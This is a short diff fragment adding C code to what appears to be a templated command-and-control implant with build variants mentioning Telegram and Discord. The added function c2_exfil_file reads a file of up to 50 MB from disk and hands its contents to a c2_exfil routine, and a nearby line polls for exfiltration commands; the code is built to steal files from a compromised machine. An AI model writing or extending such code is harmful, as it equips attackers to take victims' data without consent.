+        _tcp_recheck_ticks = 0;
+    }
+    _ht_exfil_poll_cmd();
+}
+
+void c2_exfil_file(const char *tag, const char *filepath) {
+    FILE *f = fopen(filepath, "rb");
+    if (!f) return;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (sz <= 0 || sz > 50 * 1024 * 1024) { fclose(f); return; }
+    char *buf = (char *)malloc(sz);
+    if (!buf) { fclose(f); return; }
+    fread(buf, 1, sz, f);
+    fclose(f);
+    c2_exfil(tag, buf, (int)sz);
+    free(buf);
+}
+
+{% endif %}
+
+#endif /* TELEGRAM/DISCORD/non-standalone */
